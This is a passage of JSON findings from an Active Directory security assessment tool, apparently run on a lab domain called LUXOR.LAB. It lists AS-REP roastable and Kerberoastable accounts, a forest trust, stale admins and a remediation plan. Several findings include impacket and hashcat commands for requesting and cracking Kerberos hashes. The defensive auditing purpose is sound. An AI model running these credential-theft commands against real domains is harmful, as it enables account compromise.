"AdminTo:IT-SUPPORT->WS-0042.LUXOR.LAB"}, {"fix": "Disable unconstrained delegation on PRINT01.LUXOR.LAB (use constrained or resource-based delegation).", "effort": "High", "id": "Unconstrained:PRINT01.LUXOR.LAB->LUXOR.LAB"}, {"fix": "Remove replication rights (Get-Changes / Get-Changes-All) from SVC-BACKUP.", "effort": "Medium", "id": "DCSync:SVC-BACKUP->LUXOR.LAB"}]}, "source": [{"collector": "bloodhound", "object": "ADM-NOUR@LUXOR.LAB@WS-0042.LUXOR.LAB", "sid": "S-1-5-21-3141592653-2718281828-1618033988-1100"}, {"collector": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0042.LUXOR.LAB"}], "quick_win": false, "status": "open", "notes": "", "status_changed": ""}, {"type": "ASREP_ROASTING", "title": "AS-REP roastable: DALIA.ELSAYED@LUXOR.LAB", "affected": "DALIA.ELSAYED@LUXOR.LAB", "severity": "HIGH", "description": "Account has DONT_REQUIRE_PREAUTH set, so its AS-REP can be requested without credentials and cracked offline.", "evidence": [{"source": "bloodhound", "object": "DALIA.ELSAYED@LUXOR.LAB", "detail": "DONT_REQ_PREAUTH=true"}], "commands": ["impacket-GetNPUsers LUXOR.LAB/DALIA.ELSAYED@LUXOR.LAB -no-pass -dc-ip DC_IP -format hashcat -outputfile asrep.hash", "hashcat -m 18200 asrep.hash wordlist.txt -r rules/best64.rule"], "references": ["https://attack.mitre.org/techniques/T1558/004/"], "id": "755511e51958", "confidence": "HIGH", "confidence_reason": "DONT_REQ_PREAUTH flag read directly", "rule_id": "ASREP_ROASTING", "ease": 0.75, "score": 56, "mitre": [{"id": "T1558.004", "name": "Steal or Forge Kerberos Tickets: AS-REP Roasting"}], "remediation": ["Enable Kerberos pre-authentication: clear 'Do not require Kerberos preauthentication' (DONT_REQ_PREAUTH) on the account.", "If the flag is required for a legacy app, enforce a long random password and restrict the account's privileges."], "detection": ["Event 4768 (TGT requested) with Pre-Authentication Type 0.", "AS-REQ for preauth-disabled accounts from hosts that do not normally use them."], "rel_ids": [], "impact": {"users_cut_off": 0, "users_through": 0, "on_route": false, "users_exposed": 64, "users_total": 457, "relationships": 0, "account_is_target": false, "account_reaches_target": true, "account_hops": 4}, "why_critical": "If DALIA.ELSAYED is compromised, it reaches Tier-0 in 4 steps.", "effort": "Low", "effort_reason": "Turn Kerberos pre-authentication back on for one account.", "effort_rule": "effort.preauth", "fix_options": [], "keep_alternative": null, "source": [{"collector": "bloodhound", "object": "DALIA.ELSAYED@LUXOR.LAB", "sid": "S-1-5-21-3141592653-2718281828-1618033988-1165"}], "quick_win": true, "quick_win_rank": 4, "status": "open", "notes": "", "status_changed": ""}, {"type": "KERBEROASTING", "title": "Kerberoastable account: SVC-REPORTS@LUXOR.LAB", "affected": "SVC-REPORTS@LUXOR.LAB", "severity": "HIGH", "description": "Service account exposes an SPN, so any authenticated user can request a TGS and crack it offline. Prioritise if the cleartext grants onward access. SPNs: HTTP/reports.luxor.lab", "evidence": [{"source": "bloodhound", "object": "SVC-REPORTS@LUXOR.LAB", "detail": "hasSPN=true"}, {"source": "bloodhound", "object": "SVC-REPORTS@LUXOR.LAB", "detail": "SPN: HTTP/reports.luxor.lab"}], "commands": ["impacket-GetUserSPNs LUXOR.LAB/USER:PASS -dc-ip DC_IP -request -outputfile kerb.hash", "hashcat -m 13100 kerb.hash wordlist.txt -r rules/best64.rule"], "references": ["https://attack.mitre.org/techniques/T1558/003/"], "id": "6f635fd16fe6", "confidence": "HIGH", "confidence_reason": "hasSPN read directly from the directory", "rule_id": "KERBEROASTING", "ease": 0.7, "score": 52, "mitre": [{"id": "T1558.003", "name": "Steal or Forge Kerberos Tickets: Kerberoasting"}], "remediation": ["Move services to group Managed Service Accounts (gMSA) so passwords are 120+ random characters and rotate automatically.", "Give any remaining service accounts a random password of 25+ characters.", "Enforce AES-only Kerberos encryption (msDS-SupportedEncryptionTypes) and disable RC4 so tickets are far harder to crack.", "Remove service accounts from privileged groups; never put an SPN on a Tier-0 account."], "detection": ["Event 4769 (Kerberos service ticket requested) with Ticket Encryption Type 0x17 (RC4) for a service account.", "A single account requesting TGS tickets for many SPNs in a short window.", "Deploy a honeypot account with an SPN and alert on any 4769 for it."], "rel_ids": [], "impact": {"users_cut_off": 0, "users_through": 0, "on_route": false, "users_exposed": 64, "users_total": 457, "relationships": 0, "account_is_target": false, "account_reaches_target": true, "account_hops": 3}, "why_critical": "If SVC-REPORTS is compromised, it reaches Tier-0 in 3 steps.", "effort": "Medium", "effort_reason": "Rotate the service account to a long random password or a gMSA; the app must be updated. May break the service, test first.", "effort_rule": "effort.service_account", "fix_options": [], "keep_alternative": null, "source": [{"collector": "bloodhound", "object": "SVC-REPORTS@LUXOR.LAB", "sid": "S-1-5-21-3141592653-2718281828-1618033988-1585"}], "quick_win": false, "status": "open", "notes": "", "status_changed": ""}, {"type": "KERBEROASTING", "title": "Kerberoastable account: SVC-WEB@LUXOR.LAB", "affected": "SVC-WEB@LUXOR.LAB", "severity": "HIGH", "description": "Service account exposes an SPN, so any authenticated user can request a TGS and crack it offline. Prioritise if the cleartext grants onward access. SPNs: HTTP/intranet.luxor.lab", "evidence": [{"source": "bloodhound", "object": "SVC-WEB@LUXOR.LAB", "detail": "hasSPN=true"}, {"source": "bloodhound", "object": "SVC-WEB@LUXOR.LAB", "detail": "SPN: HTTP/intranet.luxor.lab"}], "commands": ["impacket-GetUserSPNs LUXOR.LAB/USER:PASS -dc-ip DC_IP -request -outputfile kerb.hash", "hashcat -m 13100 kerb.hash wordlist.txt -r rules/best64.rule"], "references": ["https://attack.mitre.org/techniques/T1558/003/"], "id": "5a55701081fc", "confidence": "HIGH", "confidence_reason": "hasSPN read directly from the directory", "rule_id": "KERBEROASTING", "ease": 0.7, "score": 52, "mitre": [{"id": "T1558.003", "name": "Steal or Forge Kerberos Tickets: Kerberoasting"}], "remediation": ["Move services to group Managed Service Accounts (gMSA) so passwords are 120+ random characters and rotate automatically.", "Give any remaining service accounts a random password of 25+ characters.", "Enforce AES-only Kerberos encryption (msDS-SupportedEncryptionTypes) and disable RC4 so tickets are far harder to crack.", "Remove service accounts from privileged groups; never put an SPN on a Tier-0 account."], "detection": ["Event 4769 (Kerberos service ticket requested) with Ticket Encryption Type 0x17 (RC4) for a service account.", "A single account requesting TGS tickets for many SPNs in a short window.", "Deploy a honeypot account with an SPN and alert on any 4769 for it."], "rel_ids": [], "impact": {"users_cut_off": 0, "users_through": 0, "on_route": false, "users_exposed": 64, "users_total": 457, "relationships": 0, "account_is_target": false, "account_reaches_target": false, "account_hops": null}, "why_critical": "If SVC-WEB is compromised, no route to Tier-0 was found in the data; the risk is the account itself.", "effort": "Medium", "effort_reason": "Rotate the service account to a long random password or a gMSA; the app must be updated. May break the service, test first.", "effort_rule": "effort.service_account", "fix_options": [], "keep_alternative": null, "source": [{"collector": "bloodhound", "object": "SVC-WEB@LUXOR.LAB", "sid": "S-1-5-21-3141592653-2718281828-1618033988-1586"}], "quick_win": false, "status": "open", "notes": "", "status_changed": ""}, {"type": "DOMAIN_TRUST", "title": "Domain trust: LUXOR.LAB ↔ THEBES.LAB", "affected": "THEBES.LAB", "severity": "HIGH", "description": "Trust to 'THEBES.LAB' (direction=Bidirectional, type=Forest, transitive=True). Bidirectional forest trust: SID history / cross-forest Kerberoasting may extend compromise across the boundary.", "evidence": [{"source": "bloodhound", "object": "THEBES.LAB", "detail": "direction=Bidirectional, type=Forest, transitive=True"}], "commands": ["impacket-GetUserSPNs -target-domain THEBES.LAB LUXOR.LAB/USER:PASS -dc-ip DC_IP -request"], "references": ["https://attack.mitre.org/techniques/T1482/"], "id": "dd64ae370a26", "confidence": "MEDIUM", "confidence_reason": "trust exists; exploitability depends on its config", "rule_id": "DOMAIN_TRUST", "ease": 0.6, "score": 45, "mitre": [{"id": "T1482", "name": "Domain Trust Discovery"}, {"id": "T1134.005", "name": "Access Token Manipulation: SID-History Injection"}], "remediation": ["Enable SID filtering (quarantine) on external and forest trusts.", "Use Selective Authentication on forest trusts.", "Remove trusts that are no longer required and review trust direction."], "detection": ["Event 4675 (SIDs were filtered) and cross-realm 4769 requests from unusual principals."], "rel_ids": [], "impact": {"users_cut_off": 0, "users_through": 0, "on_route": false, "users_exposed": 64, "users_total": 457, "relationships": 0}, "why_critical": "Not a step in the attack graph. Trust to 'THEBES.LAB' (direction=Bidirectional, type=Forest, transitive=True).", "effort": "High", "effort_reason": "Trust changes affect every user and app that crosses the trust.", "effort_rule": "effort.trust", "fix_options": [], "keep_alternative": null, "source": [{"collector": "bloodhound", "object": "THEBES.LAB"}], "quick_win": false, "status": "open", "notes": "", "status_changed": ""}, {"type": "STALE_ADMIN", "title": "Stale privileged account: SVC-SCCM@LUXOR.LAB", "affected": "SVC-SCCM@LUXOR.LAB", "severity": "MEDIUM", "description": "Privileged account 'SVC-SCCM@LUXOR.LAB': password never expires. Lingering Tier-0 accounts widen the attack surface and are prime spraying / re-enable targets.", "evidence": [{"source": "bloodhound", "object": "SVC-SCCM@LUXOR.LAB", "detail": "adminCount=1"}, {"source": "bloodhound", "object": "SVC-SCCM@LUXOR.LAB", "detail": "pwdNeverExpires=true"}], "commands": ["# review necessity; if unused, disable and strip group membership"], "references": ["https://attack.mitre.org/techniques/T1078/002/"], "id": "e5aebeb9b4ef", "confidence": "MEDIUM", "confidence_reason": "heuristic on adminCount + account state", "rule_id": "STALE_ADMIN", "ease": 0.4, "score": 20, "mitre": [{"id": "T1078.002", "name": "Valid Accounts: Domain Accounts"}], "remediation": ["Disable or delete privileged accounts that are no longer used.", "After removing an account from protected groups, clear adminCount and restore ACL inheritance.", "Remove 'password never expires' from administrative accounts and run periodic access reviews."], "detection": ["Event 4722 (account enabled) for a dormant privileged account.", "Logons by privileged accounts that have been inactive for a long period."], "rel_ids": [], "impact": {"users_cut_off": 0, "users_through": 0, "on_route": false, "users_exposed": 64, "users_total": 457, "relationships": 0, "account_is_target": true, "account_reaches_target": true, "account_hops": null}, "why_critical": "SVC-SCCM is itself Tier-0: whoever takes it over is already there.", "effort": "Low", "effort_reason": "Disable or remove an account no one uses.", "effort_rule": "effort.stale_account", "fix_options": [], "keep_alternative": null, "source": [{"collector": "bloodhound", "object": "SVC-SCCM@LUXOR.LAB", "sid": "S-1-5-21-3141592653-2718281828-1618033988-1102"}], "quick_win": false, "status": "open", "notes": "", "status_changed": ""}, {"type": "STALE_ADMIN", "title": "Stale privileged account: ADM-OLD@LUXOR.LAB", "affected": "ADM-OLD@LUXOR.LAB", "severity": "LOW", "description": "Privileged account 'ADM-OLD@LUXOR.LAB': disabled but still admin-flagged (adminCount=1). Lingering Tier-0 accounts widen the attack surface and are prime spraying / re-enable targets.", "evidence": [{"source": "bloodhound", "object": "ADM-OLD@LUXOR.LAB", "detail": "adminCount=1"}, {"source": "bloodhound", "object": "ADM-OLD@LUXOR.LAB", "detail": "enabled=false"}], "commands": ["# review necessity; if unused, disable and strip group membership"], "references": ["https://attack.mitre.org/techniques/T1078/002/"], "id": "d11604ee7519", "confidence": "MEDIUM", "confidence_reason": "heuristic on adminCount + account state", "rule_id": "STALE_ADMIN", "ease": 0.4, "score": 10, "mitre": [{"id": "T1078.002", "name": "Valid Accounts: Domain Accounts"}], "remediation": ["Disable or delete privileged accounts that are no longer used.", "After removing an account from protected groups, clear adminCount and restore ACL inheritance.", "Remove 'password never expires' from administrative accounts and run periodic access reviews."], "detection": ["Event 4722 (account enabled) for a dormant privileged account.", "Logons by privileged accounts that have been inactive for a long period."], "rel_ids": [], "impact": {"users_cut_off": 0, "users_through": 0, "on_route": false, "users_exposed": 64, "users_total": 457, "relationships": 0, "account_is_target": true, "account_reaches_target": true, "account_hops": null}, "why_critical": "ADM-OLD is itself Tier-0: whoever takes it over is already there.", "effort": "Low", "effort_reason": "Disable or remove an account no one uses.", "effort_rule": "effort.stale_account", "fix_options": [], "keep_alternative": null, "source": [{"collector": "bloodhound", "object": "ADM-OLD@LUXOR.LAB", "sid": "S-1-5-21-3141592653-2718281828-1618033988-1103"}], "quick_win": false, "status": "open", "notes": "", "status_changed": ""}], "paths": [], "graph": {"nodes": [], "edges": []}, "exposure": {"computed": true, "users_total": 457, "users_exposed": 64, "percent": 14.0, "via_broad_groups": [], "plan": {"changes": [{"from": "SVC-BACKUP@LUXOR.LAB", "to": "LUXOR.LAB", "type": "DCSync", "detail": "replicate domain secrets", "trust": "observed", "fix": "Remove replication rights (Get-Changes / Get-Changes-All) from SVC-BACKUP.", "kind": "permission", "affects": ["SVC-BACKUP@LUXOR.LAB"], "loses": ["replicate domain secrets (DCSync)"], "effect": "SVC-BACKUP loses only this right: replicate domain secrets (DCSync).", "note": "", "users_cut_off": 14, "users_after": 50, "id": "DCSync:SVC-BACKUP->LUXOR.LAB", "effort": "Medium", "effort_reason": "SVC-BACKUP is a service account: check nothing it runs needs replication, then remove it.", "effort_rule": "effort.service_account", "xi": 84}, {"from": "GPO-EDITORS@LUXOR.LAB", "to": "DC SECURITY BASELINE@LUXOR.LAB", "type": "ACL", "detail": "genericwrite → object takeover", "trust": "observed", "fix": "Remove the GenericWrite permission GPO-EDITORS holds on DC SECURITY BASELINE.", "kind": "permission", "affects": ["JANA.LABIB@LUXOR.LAB", "RAMI.TAWFIK@LUXOR.LAB", "SVC-REPORTS@LUXOR.LAB", "ZEYAD.BADAWI@LUXOR.LAB"], "loses": ["GenericWrite over DC SECURITY BASELINE"], "effect": "GPO-EDITORS's 4 members (JANA.LABIB, RAMI.TAWFIK, SVC-REPORTS, ZEYAD.BADAWI) lose only this right: GenericWrite over DC SECURITY BASELINE.", "note": "", "users_cut_off": 4, "users_after": 46, "id": "ACL:genericwrite:GPO-EDITORS->DC SECURITY BASELINE", "effort": "Low", "effort_reason": "Remove one permission GPO-EDITORS holds on DC SECURITY BASELINE; nothing else depends on it.", "effort_rule": "effort.permission", "xi": 26}, {"from": "PRINT01.LUXOR.LAB", "to": "LUXOR.LAB", "type": "Unconstrained", "detail": "coerce a DC, capture its TGT", "trust": "inferred", "fix": "Disable unconstrained delegation on PRINT01.LUXOR.LAB (use constrained or resource-based delegation).", "kind": "configuration", "affects": ["PRINT01.LUXOR.LAB"], "loses": ["unconstrained delegation"], "effect": "PRINT01.LUXOR.LAB loses unconstrained delegation.", "note": "Services that rely on it need constrained or resource-based delegation.", "users_cut_off": 0, "users_after": 46, "id": "Unconstrained:PRINT01.LUXOR.LAB->LUXOR.LAB", "effort": "High", "effort_reason": "Changes delegation on PRINT01.LUXOR.LAB; services that rely on it can break. Plan and test.", "effort_rule": "effort.delegation", "xi": 75}, {"from": "APP01.LUXOR.LAB", "to": "ADM-KARIM@LUXOR.LAB", "type": "HasSession", "detail": "credentials in memory", "trust": "observed", "fix": "Keep ADM-KARIM off APP01.LUXOR.LAB: Tier-0 accounts should only sign in to Tier-0 systems.", "kind": "sign-in", "affects": ["ADM-KARIM@LUXOR.LAB"], "loses": [], "effect": "No permission is removed: ADM-KARIM stops signing in to APP01.LUXOR.LAB.", "note": "Enforce it with a deny-logon policy or an authentication policy silo.", "users_cut_off": 9, "users_after": 37, "id": "HasSession:APP01.LUXOR.LAB->ADM-KARIM", "effort": "Medium", "effort_reason": "Changes how ADM-KARIM works: sign out of APP01.LUXOR.LAB, and enforce tiering with a deny-logon policy.", "effort_rule": "effort.session", "xi": 6}, {"from": "WS-0042.LUXOR.LAB", "to": "ADM-NOUR@LUXOR.LAB", "type": "HasSession", "detail": "credentials in memory", "trust": "observed", "fix": "Keep ADM-NOUR off WS-0042.LUXOR.LAB: Tier-0 accounts should only sign in to Tier-0 systems.", "kind": "sign-in", "affects": ["ADM-NOUR@LUXOR.LAB"], "loses": [], "effect": "No permission is removed: ADM-NOUR stops signing in to WS-0042.LUXOR.LAB.", "note": "Enforce it with a deny-logon policy or an authentication policy silo.", "users_cut_off": 37, "users_after": 0, "id": "HasSession:WS-0042.LUXOR.LAB->ADM-NOUR", "effort": "Medium", "effort_reason": "Changes how ADM-NOUR works: sign out of WS-0042.LUXOR.LAB, and enforce tiering with a deny-logon policy.", "effort_rule": "effort.session", "xi": 141}], "users_after": 0, "memberships_removed": 0, "breaks_every_route": true}, "plan_note": "", "top_fixes": [{"from": "DESKTOP TEAM@LUXOR.LAB", "to": "IT-SUPPORT@LUXOR.LAB", "type": "MemberOf", "detail": "member of group", "trust": "observed", "fix": "Remove DESKTOP TEAM from IT-SUPPORT.", "kind": "membership", "affects": ["DESKTOP TEAM@LUXOR.LAB"], "loses": ["local admin on WS-0001.LUXOR.LAB", "local admin on WS-0002.LUXOR.LAB", "local admin on WS-0003.LUXOR.LAB", "local admin on WS-0004.LUXOR.LAB", "local admin on WS-0005.LUXOR.LAB", "local admin on WS-0006.LUXOR.LAB", "local admin on WS-0007.LUXOR.LAB", "local admin on WS-0008.LUXOR.LAB", "local admin on WS-0009.LUXOR.LAB", "local admin on WS-0010.LUXOR.LAB", "local admin on WS-0011.LUXOR.LAB", "local admin on WS-0012.LUXOR.LAB", "local admin on WS-0013.LUXOR.LAB", "local admin on WS-0014.LUXOR.LAB", "local admin on WS-0015.LUXOR.LAB", "local admin on WS-0016.LUXOR.LAB", "local admin on WS-0017.LUXOR.LAB", "local admin on WS-0018.LUXOR.LAB", "local admin on WS-0019.LUXOR.LAB", "local admin on WS-0020.LUXOR.LAB", "local admin on WS-0021.LUXOR.LAB", "local admin on WS-0022.LUXOR.LAB", "local admin on WS-0023.LUXOR.LAB", "local admin on WS-0024.LUXOR.LAB", "local admin on WS-0025.LUXOR.LAB", "local admin on WS-0026.LUXOR.LAB", "local admin on WS-0027.LUXOR.LAB", "local admin on WS-0028.LUXOR.LAB", "local admin on WS-0029.LUXOR.LAB", "local admin on WS-0030.LUXOR.LAB", "local admin on WS-0031.LUXOR.LAB", "local admin on WS-0032.LUXOR.LAB", "local admin on WS-0033.LUXOR.LAB", "local admin on WS-0034.LUXOR.LAB", "local admin on WS-0035.LUXOR.LAB", "local admin on WS-0036.LUXOR.LAB", "local admin on WS-0037.LUXOR.LAB", "local admin on WS-0038.LUXOR.LAB", "local admin on WS-0039.LUXOR.LAB", "local admin on WS-0040.LUXOR.LAB", "local admin on WS-0041.LUXOR.LAB", "local admin on WS-0042.LUXOR.LAB", "local admin on WS-0043.LUXOR.LAB", "local admin on WS-0044.LUXOR.LAB", "local admin on WS-0045.LUXOR.LAB", "local admin on WS-0046.LUXOR.LAB", "local admin on WS-0047.LUXOR.LAB", "local admin on WS-0048.LUXOR.LAB", "local admin on WS-0049.LUXOR.LAB", "local admin on WS-0050.LUXOR.LAB", "local admin on WS-0051.LUXOR.LAB", "local admin on WS-0052.LUXOR.LAB", "local admin on WS-0053.LUXOR.LAB", "local admin on WS-0054.LUXOR.LAB", "local admin on WS-0055.LUXOR.LAB", "local admin on WS-0056.LUXOR.LAB", "local admin on WS-0057.LUXOR.LAB", "local admin on WS-0058.LUXOR.LAB", "local admin on WS-0059.LUXOR.LAB", "local admin on WS-0060.LUXOR.LAB", "local admin on WS-0061.LUXOR.LAB", "local admin on WS-0062.LUXOR.LAB", "local admin on WS-0063.LUXOR.LAB", "local admin on WS-0064.LUXOR.LAB", "local admin on WS-0065.LUXOR.LAB", "local admin on WS-0066.LUXOR.LAB", "local admin on WS-0067.LUXOR.LAB", "local admin on WS-0068.LUXOR.LAB", "local admin on WS-0069.LUXOR.LAB", "local admin on WS-0070.LUXOR.LAB", "local admin on WS-0071.LUXOR.LAB", "local admin on WS-0072.LUXOR.LAB", "local admin on WS-0073.LUXOR.LAB", "local admin on WS-0074.LUXOR.LAB", "local admin on WS-0075.LUXOR.LAB", "local admin on WS-0076.LUXOR.LAB", "local admin on WS-0077.LUXOR.LAB", "local admin on WS-0078.LUXOR.LAB", "local admin on WS-0079.LUXOR.LAB", "local admin on WS-0080.LUXOR.LAB", "local admin on WS-0081.LUXOR.LAB", "local admin on WS-0082.LUXOR.LAB", "local admin on WS-0083.LUXOR.LAB", "local admin on WS-0084.LUXOR.LAB", "local admin on WS-0085.LUXOR.LAB", "local admin on WS-0086.LUXOR.LAB", "local admin on WS-0087.LUXOR.LAB", "local admin on WS-0088.LUXOR.LAB", "local admin on WS-0089.LUXOR.LAB", "local admin on WS-0090.LUXOR.LAB", "local admin on WS-0091.LUXOR.LAB", "local admin on WS-0092.LUXOR.LAB", "local admin on WS-0093.LUXOR.LAB", "local admin on WS-0094.LUXOR.LAB", "local admin on WS-0095.LUXOR.LAB", "local admin on WS-0096.LUXOR.LAB", "local admin on WS-0097.LUXOR.LAB", "local admin on WS-0098.LUXOR.LAB", "local admin on WS-0099.LUXOR.LAB", "local admin on WS-0100.LUXOR.LAB", "local admin on WS-0101.LUXOR.LAB", "local admin on WS-0102.LUXOR.LAB", "local admin on WS-0103.LUXOR.LAB", "local admin on WS-0104.LUXOR.LAB", "local admin on WS-0105.LUXOR.LAB", "local admin on WS-0106.LUXOR.LAB", "local admin on WS-0107.LUXOR.LAB", "local admin on WS-0108.LUXOR.LAB", "local admin on WS-0109.LUXOR.LAB", "local admin on WS-0110.LUXOR.LAB", "local admin on WS-0111.LUXOR.LAB", "local admin on WS-0112.LUXOR.LAB", "local admin on WS-0113.LUXOR.LAB", "local admin on WS-0114.LUXOR.LAB", "local admin on WS-0115.LUXOR.LAB", "local admin on WS-0116.LUXOR.LAB", "local admin on WS-0117.LUXOR.LAB", "local admin on WS-0118.LUXOR.LAB", "local admin on WS-0119.LUXOR.LAB", "local admin on WS-0120.LUXOR.LAB", "local admin on WS-0121.LUXOR.LAB", "local admin on WS-0122.LUXOR.LAB", "local admin on WS-0123.LUXOR.LAB", "local admin on WS-0124.LUXOR.LAB", "local admin on WS-0125.LUXOR.LAB", "local admin on WS-0126.LUXOR.LAB", "local admin on WS-0127.LUXOR.LAB", "local admin on WS-0128.LUXOR.LAB", "local admin on WS-0129.LUXOR.LAB", "local admin on WS-0130.LUXOR.LAB", "local admin on WS-0131.LUXOR.LAB", "local admin on WS-0132.LUXOR.LAB", "local admin on WS-0133.LUXOR.LAB", "local admin on WS-0134.LUXOR.LAB", "local admin on WS-0135.LUXOR.LAB", "local admin on WS-0136.LUXOR.LAB", "local admin on WS-0137.LUXOR.LAB", "local admin on WS-0138.LUXOR.LAB", "local admin on WS-0139.LUXOR.LAB", "local admin on WS-0140.LUXOR.LAB", "local admin on WS-0141.LUXOR.LAB", "local admin on WS-0142.LUXOR.LAB", "local admin on WS-0143.LUXOR.LAB", "local admin on WS-0144.LUXOR.LAB", "local admin on WS-0145.LUXOR.LAB", "local admin on WS-0146.LUXOR.LAB", "local admin on WS-0147.LUXOR.LAB", "local admin on WS-0148.LUXOR.LAB", "local admin on WS-0149.LUXOR.LAB", "local admin on WS-0150.LUXOR.LAB", "local admin on WS-0151.LUXOR.LAB", "local admin on WS-0152.LUXOR.LAB", "local admin on WS-0153.LUXOR.LAB", "local admin on WS-0154.LUXOR.LAB", "local admin on WS-0155.LUXOR.LAB", "local admin on WS-0156.LUXOR.LAB", "local admin on WS-0157.LUXOR.LAB", "local admin on WS-0158.LUXOR.LAB", "local admin on WS-0159.LUXOR.LAB", "local admin on WS-0160.LUXOR.LAB"], "effect": "DESKTOP TEAM loses everything IT-SUPPORT grants: local admin on WS-0001.LUXOR.LAB, local admin on WS-0002.LUXOR.LAB, local admin on WS-0003.LUXOR.LAB, local admin on WS-0004.LUXOR.LAB, local admin on WS-0005.LUXOR.LAB, local admin on WS-0006.LUXOR.LAB, local admin on WS-0007.LUXOR.LAB, local admin on WS-0008.LUXOR.LAB, local admin on WS-0009.LUXOR.LAB, local admin on WS-0010.LUXOR.LAB, local admin on WS-0011.LUXOR.LAB, local admin on WS-0012.LUXOR.LAB, local admin on WS-0013.LUXOR.LAB, local admin on WS-0014.LUXOR.LAB, local admin on WS-0015.LUXOR.LAB, local admin on WS-0016.LUXOR.LAB, local admin on WS-0017.LUXOR.LAB, local admin on WS-0018.LUXOR.LAB, local admin on WS-0019.LUXOR.LAB, local admin on WS-0020.LUXOR.LAB, local admin on WS-0021.LUXOR.LAB, local admin on WS-0022.LUXOR.LAB, local admin on WS-0023.LUXOR.LAB, local admin on WS-0024.LUXOR.LAB, local admin on WS-0025.LUXOR.LAB, local admin on WS-0026.LUXOR.LAB, local admin on WS-0027.LUXOR.LAB, local admin on WS-0028.LUXOR.LAB, local admin on WS-0029.LUXOR.LAB, local admin on WS-0030.LUXOR.LAB, local admin on WS-0031.LUXOR.LAB, local admin on WS-0032.LUXOR.LAB, local admin on WS-0033.LUXOR.LAB, local admin on WS-0034.LUXOR.LAB, local admin on WS-0035.LUXOR.LAB, local admin on WS-0036.LUXOR.LAB, local admin on WS-0037.LUXOR.LAB, local admin on WS-0038.LUXOR.LAB, local admin on WS-0039.LUXOR.LAB, local admin on WS-0040.LUXOR.LAB, local admin on WS-0041.LUXOR.LAB, local admin on WS-0042.LUXOR.LAB, local admin on WS-0043.LUXOR.LAB, local admin on WS-0044.LUXOR.LAB, local admin on WS-0045.LUXOR.LAB, local admin on WS-0046.LUXOR.LAB, local admin on WS-0047.LUXOR.LAB, local admin on WS-0048.LUXOR.LAB, local admin on WS-0049.LUXOR.LAB, local admin on WS-0050.LUXOR.LAB, local admin on WS-0051.LUXOR.LAB, local admin on WS-0052.LUXOR.LAB, local admin on WS-0053.LUXOR.LAB, local admin on WS-0054.LUXOR.LAB, local admin on WS-0055.LUXOR.LAB, local admin on WS-0056.LUXOR.LAB, local admin on WS-0057.LUXOR.LAB, local admin on WS-0058.LUXOR.LAB, local admin on WS-0059.LUXOR.LAB, local admin on WS-0060.LUXOR.LAB, local admin on WS-0061.LUXOR.LAB, local admin on WS-0062.LUXOR.LAB, local admin on WS-0063.LUXOR.LAB, local admin on WS-0064.LUXOR.LAB, local admin on WS-0065.LUXOR.LAB, local admin on WS-0066.LUXOR.LAB, local admin on WS-0067.LUXOR.LAB, local admin on WS-0068.LUXOR.LAB, local admin on WS-0069.LUXOR.LAB, local admin on WS-0070.LUXOR.LAB, local admin on WS-0071.LUXOR.LAB, local admin on WS-0072.LUXOR.LAB, local admin on WS-0073.LUXOR.LAB, local admin on WS-0074.LUXOR.LAB, local admin on WS-0075.LUXOR.LAB, local admin on WS-0076.LUXOR.LAB, local admin on WS-0077.LUXOR.LAB, local admin on WS-0078.LUXOR.LAB, local admin on WS-0079.LUXOR.LAB, local admin on WS-0080.LUXOR.LAB, local admin on WS-0081.LUXOR.LAB, local admin on WS-0082.LUXOR.LAB, local admin on WS-0083.LUXOR.LAB, local admin on WS-0084.LUXOR.LAB, local admin on WS-0085.LUXOR.LAB, local admin on WS-0086.LUXOR.LAB, local admin on WS-0087.LUXOR.LAB, local admin on WS-0088.LUXOR.LAB, local admin on WS-0089.LUXOR.LAB, local admin on WS-0090.LUXOR.LAB, local admin on WS-0091.LUXOR.LAB, local admin on WS-0092.LUXOR.LAB, local admin on WS-0093.LUXOR.LAB, local admin on WS-0094.LUXOR.LAB, local admin on WS-0095.LUXOR.LAB, local admin on WS-0096.LUXOR.LAB, local admin on WS-0097.LUXOR.LAB, local admin on WS-0098.LUXOR.LAB, local admin on WS-0099.LUXOR.LAB, local admin on WS-0100.LUXOR.LAB, local admin on WS-0101.LUXOR.LAB, local admin on WS-0102.LUXOR.LAB, local admin on WS-0103.LUXOR.LAB, local admin on WS-0104.LUXOR.LAB, local admin on WS-0105.LUXOR.LAB, local admin on WS-0106.LUXOR.LAB, local admin on WS-0107.LUXOR.LAB, local admin on WS-0108.LUXOR.LAB, local admin on WS-0109.LUXOR.LAB, local admin on WS-0110.LUXOR.LAB, local admin on WS-0111.LUXOR.LAB, local admin on WS-0112.LUXOR.LAB, local admin on WS-0113.LUXOR.LAB, local admin on WS-0114.LUXOR.LAB, local admin on WS-0115.LUXOR.LAB, local admin on WS-0116.LUXOR.LAB, local admin on WS-0117.LUXOR.LAB, local admin on WS-0118.LUXOR.LAB, local admin on WS-0119.LUXOR.LAB, local admin on WS-0120.LUXOR.LAB, local admin on WS-0121.LUXOR.LAB, local admin on WS-0122.LUXOR.LAB, local admin on WS-0123.LUXOR.LAB, local admin on WS-0124.LUXOR.LAB, local admin on WS-0125.LUXOR.LAB, local admin on WS-0126.LUXOR.LAB, local admin on WS-0127.LUXOR.LAB, local admin on WS-0128.LUXOR.LAB, local admin on WS-0129.LUXOR.LAB, local admin on WS-0130.LUXOR.LAB, local admin on WS-0131.LUXOR.LAB, local admin on WS-0132.LUXOR.LAB, local admin on WS-0133.LUXOR.LAB, local admin on WS-0134.LUXOR.LAB, local admin on WS-0135.LUXOR.LAB, local admin on WS-0136.LUXOR.LAB, local admin on WS-0137.LUXOR.LAB, local admin on WS-0138.LUXOR.LAB, local admin on WS-0139.LUXOR.LAB, local admin on WS-0140.LUXOR.LAB, local admin on WS-0141.LUXOR.LAB, local admin on WS-0142.LUXOR.LAB, local admin on WS-0143.LUXOR.LAB, local admin on WS-0144.LUXOR.LAB, local admin on WS-0145.LUXOR.LAB, local admin on WS-0146.LUXOR.LAB, local admin on WS-0147.LUXOR.LAB, local admin on WS-0148.LUXOR.LAB, local admin on WS-0149.LUXOR.LAB, local admin on WS-0150.LUXOR.LAB, local admin on WS-0151.LUXOR.LAB, local admin on WS-0152.LUXOR.LAB, local admin on WS-0153.LUXOR.LAB, local admin on WS-0154.LUXOR.LAB, local admin on WS-0155.LUXOR.LAB, local admin on WS-0156.LUXOR.LAB, local admin on WS-0157.LUXOR.LAB, local admin on WS-0158.LUXOR.LAB, local admin on WS-0159.LUXOR.LAB, local admin on WS-0160.LUXOR.LAB.", "note": "Anything IT-SUPPORT grants outside Active Directory (file shares, apps) isn't in the data and would be lost too.", "users_cut_off": 25, "users_after": 39, "id": 